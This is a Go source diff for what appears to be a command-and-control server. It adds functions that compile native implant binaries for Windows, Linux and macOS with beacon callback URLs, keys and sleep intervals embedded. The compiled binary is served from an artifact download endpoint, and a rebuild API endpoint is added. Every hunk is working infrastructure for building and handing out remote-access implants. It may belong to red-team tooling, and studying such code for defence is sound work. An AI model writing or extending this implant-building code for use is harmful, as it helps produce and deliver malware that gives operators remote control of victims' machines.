@@ -28,6 +28,8 @@ import (
 	"io"
 	"net/http"
 	"net/url"
+	"os"
+	"path/filepath"
 	"strconv"
 	"strings"
 	"time"
@@ -436,6 +438,37 @@ func (s *Server) storeImplantArtifact(pg *db.DB, impl *db.C2Implant, spec shellp
 	if err != nil {
 		return err
 	}
+	// Native kinds (pe/elf/dll/macho/deb/msi/jar/apk): compile the real binary
+	// with the beacon parameters embedded, so "Artifact" downloads a runnable
+	// file instead of a build recipe. Falls back to the build script when no
+	// Go toolchain is available on this host.
+	if shellpayload.GoToolchainAvailable() && isNativeBuildKind(spec.Kind) {
+		dir := shellpayload.ArtifactDir(s.m.dir)
+		if err := os.MkdirAll(dir, 0o755); err == nil {
+			out := filepath.Join(dir, build.Filename)
+			cmd, berr := shellpayload.BuildNative(spec, out)
+			if berr == nil {
+				if data, derr := os.ReadFile(out); derr == nil {
+					log := "built with: " + cmd
+					return pg.UpdateC2ImplantBuild(impl.ID, build.Filename, out, int64(len(data)),
+						sha256Hex(string(data)), cmd, log, db.ImplantBuildOK)
+				}
+			}
+			// build failed: keep the recipe as the log so the operator can retry
+			log := build.Command
+			if log == "" {
+				log = build.LinuxScript
+			}
+			if log == "" {
+				log = build.WindowsScript
+			}
+			if log == "" {
+				log = build.Source
+			}
+			return pg.UpdateC2ImplantBuild(impl.ID, build.Filename, "", int64(len(log)),
+				sha256Hex(log), cmd, log, db.ImplantBuildError)
+		}
+	}
 	log := ""
 	status := db.ImplantBuildOK
 	switch {
@@ -451,6 +484,16 @@ func (s *Server) storeImplantArtifact(pg *db.DB, impl *db.C2Implant, spec shellp
 	}
 	return pg.UpdateC2ImplantBuild(impl.ID, build.Filename, "", int64(len(log)),
 		sha256Hex(log), build.Command, log, status)
+}
+
+// isNativeBuildKind reports whether shellpayload.BuildNative can compile the
+// kind (the Go cmd/implant targets; deb/jar/apk keep their assembly scripts).
+func isNativeBuildKind(kind string) bool {
+	switch kind {
+	case "pe", "elf", "dll", "macho":
+		return true
+	}
+	return false
 }
 
 // GET /api/c2/implants/{id}: one implant with jobs + events.
@@ -532,7 +575,90 @@ func (s *Server) getC2ImplantArtifact(w http.ResponseWriter, r *http.Request) {
 	}
 	w.Header().Set("Content-Type", "application/octet-stream")
 	w.Header().Set("Content-Disposition", `attachment; filename="`+impl.Filename+`"`)
+	// Prefer the compiled artifact on disk; fall back to the build script text
+	// (text kinds, or a native kind whose toolchain was unavailable).
+	if impl.ArtifactPath != "" {
+		if data, err := os.ReadFile(impl.ArtifactPath); err == nil {
+			_, _ = w.Write(data)
+			return
+		}
+	}
+	// Self-heal: an implant created before native builds, or on a host where
+	// the toolchain appeared later, compiles now and serves the binary.
+	if shellpayload.NativeKind(impl.Kind) && shellpayload.GoToolchainAvailable() {
+		if data, ok := s.rebuildNativeArtifact(pg, impl); ok {
+			_, _ = w.Write(data)
+			return
+		}
+	}
 	_, _ = w.Write([]byte(impl.BuildLog))
+}
+
+// rebuildNativeArtifact compiles a native implant into the artifact dir and
+// records the path; it returns the bytes on success.
+func (s *Server) rebuildNativeArtifact(pg *db.DB, impl *db.C2Implant) ([]byte, bool) {
+	spec, err := shellpayload.NormalizeSpec(shellpayload.ImplantSpec{
+		Kind: impl.Kind, OS: shellpayload.ImplantOS(impl.OS), Arch: impl.Arch,
+		Callback: impl.CallbackURL, Fallback: impl.FallbackURL, Key: impl.ImplantKey,
+		Sleep: impl.SleepSeconds, ID: impl.ImplantID,
+	})
+	if err != nil {
+		return nil, false
+	}
+	dir := shellpayload.ArtifactDir(s.m.dir)
+	if err := os.MkdirAll(dir, 0o755); err != nil {
+		return nil, false
+	}
+	out := filepath.Join(dir, shellpayload.ImplantFilename(spec))
+	cmd, berr := shellpayload.BuildNative(spec, out)
+	if berr != nil {
+		return nil, false
+	}
+	data, derr := os.ReadFile(out)
+	if derr != nil {
+		return nil, false
+	}
+	_ = pg.UpdateC2ImplantBuild(impl.ID, shellpayload.ImplantFilename(spec), out, int64(len(data)),
+		sha256Hex(string(data)), cmd, "built with: "+cmd, db.ImplantBuildOK)
+	_ = pg.AddC2Event(&impl.ID, "build", "artifact rebuilt on download", "kind="+spec.Kind)
+	return data, true
+}
+
+// POST /api/c2/implants/{id}/rebuild: compile the native binary now (the
+// Artifact download does this lazily too).
+func (s *Server) postC2Rebuild(w http.ResponseWriter, r *http.Request) {
+	pg := s.pg(w)
+	if pg == nil {
+		return
+	}
+	id, ok := pathInt(r, "id")
+	if !ok {
+		writeErr(w, 400, "invalid implant id")
+		return
+	}
+	impl, err := pg.GetC2Implant(id)
+	if err != nil {
+		writeShellErr(w, err)
+		return
+	}
+	if impl == nil {
+		writeErr(w, 404, "implant not found")
+		return
+	}
+	if !shellpayload.NativeKind(impl.Kind) {
+		writeErr(w, 400, "kind "+impl.Kind+" is not a native binary; its artifact is rendered as text/script")
+		return
+	}
+	if !shellpayload.GoToolchainAvailable() {
+		writeErr(w, 503, "no Go toolchain on the server; install go or use the build script")
+		return
+	}
+	if _, ok := s.rebuildNativeArtifact(pg, impl); !ok {
+		writeErr(w, 500, "native build failed; see build_log")
+		return
+	}
+	fresh, _ := pg.GetC2Implant(id)
+	writeJSON(w, 200, fresh)
 }
 
 // POST /api/c2/implants/{id}/jobs: queue a command for the implant's next
